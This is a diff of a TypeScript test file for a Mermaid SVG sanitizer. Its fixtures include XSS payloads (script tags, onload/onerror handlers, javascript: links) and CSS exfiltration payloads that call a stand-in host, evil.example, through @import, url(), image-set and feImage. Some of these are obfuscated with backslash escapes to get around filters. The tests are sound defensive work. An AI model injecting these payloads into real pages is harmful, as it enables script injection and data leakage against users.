@@ -179,7 +179,7 @@ describe("streamdown-plugins off-flow mermaid scratch host", () => {
     getContextSpy.mockRestore()
   })
 
-  it("pins securityLevel strict and htmlLabels false on live browser Mermaid renders and sanitizes rendered SVG", async () => {
+  it("pins securityLevel strict, htmlLabels false, and secure keys without injecting flowchart on live renders", async () => {
     mocks.render.mockResolvedValueOnce({
       svg: '<svg id="m1" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 50" onload="alert(1)"><script>alert(2)</script><foreignObject width="20" height="20"><div>bad</div></foreignObject><g><text>Safe</text></g></svg>',
     })
@@ -187,21 +187,94 @@ describe("streamdown-plugins off-flow mermaid scratch host", () => {
 
     const rendered = await mermaid.getMermaid().render("live-sec", "graph TD; A-->B")
 
-    expect(mocks.initialize).toHaveBeenLastCalledWith(expect.objectContaining({
+    const liveConfig = mocks.initialize.mock.calls.at(-1)?.[0] as Record<string, unknown>
+    expect(liveConfig).toEqual(expect.objectContaining({
       securityLevel: "strict",
       htmlLabels: false,
-      flowchart: { htmlLabels: false },
+      secure: [
+        "secure",
+        "securityLevel",
+        "startOnLoad",
+        "maxTextSize",
+        "suppressErrorRendering",
+        "maxEdges",
+        "themeCSS",
+        "htmlLabels",
+        "flowchart",
+      ],
     }))
+    expect(liveConfig).not.toHaveProperty("flowchart")
     expect(rendered.svg).not.toContain("<script")
     expect(rendered.svg.toLowerCase()).not.toContain("foreignobject")
     expect(rendered.svg).not.toContain("onload")
     expect(rendered.svg).toContain("<text>Safe</text>")
   })
+
+  it("fails closed with empty SVG when DOMParser is unavailable", async () => {
+    mocks.render.mockResolvedValue({ svg: '<svg><script>alert(1)</script><text>Leak</text></svg>' })
+    const { mermaid, renderMermaidForShare } = await import("./streamdown-plugins")
+    const { sanitizeMermaidSvg } = await import("./mermaid-svg-sanitizer")
+    vi.stubGlobal("DOMParser", undefined)
+    try {
+      expect(sanitizeMermaidSvg('<svg><text>Leak</text></svg>')).toBe("")
+      await expect(mermaid.getMermaid().render("no-domparser", "graph TD; A-->B")).resolves.toEqual({ svg: "" })
+      await expect(renderMermaidForShare("no-domparser-share", "graph TD; A-->B")).resolves.toEqual({ svg: "" })
+    } finally {
+      vi.unstubAllGlobals()
+    }
+  })
+
+  it("blocks %%{init}%% themeCSS and htmlLabels overrides in Mermaid 11 without deprecation warnings", async () => {
+    const { MERMAID_SECURITY_CONFIG } = await import("./streamdown-plugins")
+    const actualStreamdownMermaid = await vi.importActual<typeof import("@streamdown/mermaid")>("@streamdown/mermaid")
+    const warnSpy = vi.spyOn(console, "warn").mockImplementation(() => {})
+    const svgProto = SVGElement.prototype as unknown as {
+      getBBox?: () => DOMRect
+      getComputedTextLength?: () => number
+    }
+    const prevGetBBox = svgProto.getBBox
+    const prevGetComputedTextLength = svgProto.getComputedTextLength
+    svgProto.getBBox = () => ({
+      x: 0,
+      y: 0,
+      width: 100,
+      height: 24,
+      top: 0,
+      left: 0,
+      bottom: 24,
+      right: 100,
+      toJSON: () => ({}),
+    })
+    svgProto.getComputedTextLength = () => 40
+    try {
+      const realRenderer = actualStreamdownMermaid
+        .createMermaidPlugin({ config: MERMAID_SECURITY_CONFIG })
+        .getMermaid()
+      const rendered = await realRenderer.render(
+        "init-sec-check",
+        [
+          "%%{init: {'themeCSS': '@import url(\"https://evil.example/leak.css\"); rect { fill: url(https://evil.example/p.png); }', 'htmlLabels': true, 'flowchart': {'htmlLabels': true}}}%%",
+          "flowchart TD",
+          "  A[Alpha] --> B[Beta]",
+        ].join("\n"),
+      )
+      expect(rendered.svg).toContain("<svg")
+      expect(rendered.svg).not.toContain("evil.example")
+      expect(rendered.svg.toLowerCase()).not.toContain("foreignobject")
+      expect(warnSpy.mock.calls.flat().join(" ")).not.toContain("flowchart.htmlLabels is deprecated")
+    } finally {
+      if (prevGetBBox) svgProto.getBBox = prevGetBBox
+      else delete svgProto.getBBox
+      if (prevGetComputedTextLength) svgProto.getComputedTextLength = prevGetComputedTextLength
+      else delete svgProto.getComputedTextLength
+      warnSpy.mockRestore()
+    }
+  })
 })
 
 describe("sanitizeMermaidSvg", () => {
   it("strips active elements, event handlers, unsafe URLs, and external CSS while preserving valid Mermaid SVG", async () => {
-    const { sanitizeMermaidSvg } = await import("./streamdown-plugins")
+    const { sanitizeMermaidSvg } = await import("./mermaid-svg-sanitizer")
     const malicious = [
       '<svg id="alook-mermaid-1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 320 120" onload="alert(1)">',
       '<style>',
@@ -242,7 +315,7 @@ describe("sanitizeMermaidSvg", () => {
     const svg = doc.body.querySelector("svg")
 
     expect(svg).not.toBeNull()
-    expect(doc.body.querySelectorAll("script, foreignObject, foreignobject, iframe, object, embed, link, meta, base, set, img")).toHaveLength(0)
+    expect(doc.body.querySelectorAll("script, foreignObject, foreignobject, iframe, object, embed, link, meta, base, set, img, image")).toHaveLength(0)
     expect(svg?.getAttribute("onload")).toBeNull()
     expect(svg?.getAttribute("viewBox")).toBe("0 0 320 120")
 
@@ -257,10 +330,7 @@ describe("sanitizeMermaidSvg", () => {
       expect(link.getAttribute("xlink:href")).toBeNull()
     }
 
-    const image = svg?.querySelector("image")
-    expect(image?.getAttribute("href")).toBeNull()
-    expect(image?.getAttribute("xlink:href")).toBeNull()
-    expect(image?.getAttribute("src")).toBeNull()
+    expect(svg?.querySelector("image")).toBeNull()
 
     const useEl = svg?.querySelector("use")
     expect(useEl?.getAttribute("href")).toBe("#alook-mermaid-1_flowchart-v2-pointEnd")
@@ -287,8 +357,79 @@ describe("sanitizeMermaidSvg", () => {
     expect(svg?.querySelector("title")?.textContent).toBe("Flow Title")
   })
 
+  it("blocks stacked backslash and \\5c escape bypasses across <style>, inline style, and SVG attributes", async () => {
+    const { sanitizeMermaidSvg } = await import("./mermaid-svg-sanitizer")
+    const payload = [
+      '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100">',
+      '<style>',
+      '@\\\\69 mport url("https://evil.example/d1.css");',
+      '@\\\\\\\\69 mport "https://evil.example/d2.css";',
+      '@\\5c 69 mport url("https://evil.example/d3.css");',
+      '.a { background: \\\\75 rl(https://evil.example/a.png); }',
+      '.b { background: \\\\\\\\75 rl(https://evil.example/b.png); }',
+      '.c { background: \\5c 75 rl(https://evil.example/c.png); }',
+      '.d { background: \\1 0\\2 \\5c 69 mage-set("https://evil.example/d.png" 1x); }',
+      '.ok { fill: #2d2a26; }',
+      '</style>',
+      '<rect id="r1" width="20" height="20" style="fill: #fff; background: \\\\75 rl(https://evil.example/inline1.png); mask-image: \\\\\\\\75 rl(https://evil.example/inline2.png); list-style: \\5c 75 rl(https://evil.example/inline3.png)" />',
+      '<path id="p1" d="M0 0 L10 10" filter="\\\\75 rl(https://evil.example/f1.svg#x)" clip-path="\\\\\\\\75 rl(https://evil.example/f2.svg#x)" mask="\\5c 75 rl(https://evil.example/f3.svg#x)" fill="\\5c 69 mage-set(url(https://evil.example/f4.png) 1x)" />',
+      '</svg>',
+    ].join("")
+
+    const cleaned = sanitizeMermaidSvg(payload)
+    const doc = new DOMParser().parseFromString(cleaned, "text/html")
+    const svg = doc.body.querySelector("svg")
+    const styleText = svg?.querySelector("style")?.textContent ?? ""
+    const rectStyle = svg?.querySelector("#r1")?.getAttribute("style") ?? ""
+    const pathEl = svg?.querySelector("#p1")
+
+    expect(cleaned).not.toContain("\\")
+    expect(cleaned).not.toContain("evil.example")
+    expect(styleText.toLowerCase()).not.toContain("@import")
+    expect(styleText.toLowerCase()).not.toContain("image-set")
+    expect(styleText).toContain(".ok { fill: #2d2a26; }")
+    expect(rectStyle).toContain("fill: #fff")
+    expect(rectStyle).not.toContain("evil.example")
+    expect(pathEl?.getAttribute("filter")).toBeNull()
+    expect(pathEl?.getAttribute("clip-path")).toBeNull()
+    expect(pathEl?.getAttribute("mask")).toBeNull()
+    expect(pathEl?.getAttribute("fill")).toBeNull()
+  })
+
+  it("enforces explicit SVG element allowlist and http://www.w3.org/2000/svg namespace in Stage 2", async () => {
+    const { sanitizeMermaidSvg } = await import("./mermaid-svg-sanitizer")
+    const payload = [
+      '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 120 80">',
+      '<defs><filter id="drop"><feDropShadow dx="0" dy="1" stdDeviation="1" /><feImage href="https://evil.example/fe.png" /></filter></defs>',
+      '<xmp><img src="x" onerror="alert(1)" /></xmp>',
+      '<math><mtext><img src="x" onerror="alert(2)" /></mtext><annotation-xml encoding="text/html"><script>alert(3)</script></annotation-xml></math>',
+      '<animateColor attributeName="fill" from="red" to="blue" />',
+      '<discard begin="1s" />',
+      '<noembed><script>alert(4)</script></noembed>',
+      '<a xmlns="http://www.w3.org/1999/xhtml" href="javascript:alert(5)">html-link</a>',
+      '<g filter="url(#drop)"><rect width="40" height="20" /><text>Allowed</text></g>',
+      '</svg>',
+    ].join("")
+
+    const cleaned = sanitizeMermaidSvg(payload)
+    const doc = new DOMParser().parseFromString(cleaned, "text/html")
+    const svg = doc.body.querySelector("svg")
+
+    expect(svg).not.toBeNull()
+    expect(svg?.namespaceURI).toBe("http://www.w3.org/2000/svg")
+    expect(doc.body.querySelectorAll("xmp, math, annotation-xml, animatecolor, animateColor, feimage, feImage, discard, noembed, script, img")).toHaveLength(0)
+    expect(cleaned).not.toContain("html-link")
+    expect(cleaned).not.toContain("evil.example")
+    expect(svg?.querySelector("filter feDropShadow, filter fedropshadow")).not.toBeNull()
+    expect(svg?.querySelector("g")?.getAttribute("filter")).toBe("url(#drop)")
+    expect(svg?.querySelector("text")?.textContent).toBe("Allowed")
+    for (const el of Array.from(svg?.querySelectorAll("*") ?? [])) {
+      expect(el.namespaceURI).toBe("http://www.w3.org/2000/svg")
+    }
+  })
+
   it("neutralizes malformed HTML-breakout payloads and trailing scripts outside svg", async () => {
-    const { sanitizeMermaidSvg } = await import("./streamdown-plugins")
+    const { sanitizeMermaidSvg } = await import("./mermaid-svg-sanitizer")
     const breakout = '<svg><style>.a{fill:url(data:text/html,<script>alert(1)</script>)}</style><text>Safe</text></svg><script>alert("trailing")</script>'
     const cleaned = sanitizeMermaidSvg(breakout)
     const doc = new DOMParser().parseFromString(cleaned, "text/html")
@@ -299,7 +440,7 @@ describe("sanitizeMermaidSvg", () => {
   })
 
   it("returns empty string when input contains no svg root", async () => {
-    const { sanitizeMermaidSvg } = await import("./streamdown-plugins")
+    const { sanitizeMermaidSvg } = await import("./mermaid-svg-sanitizer")
     expect(sanitizeMermaidSvg("<script>alert(1)</script><div>nope</div>")).toBe("")
   })
 })
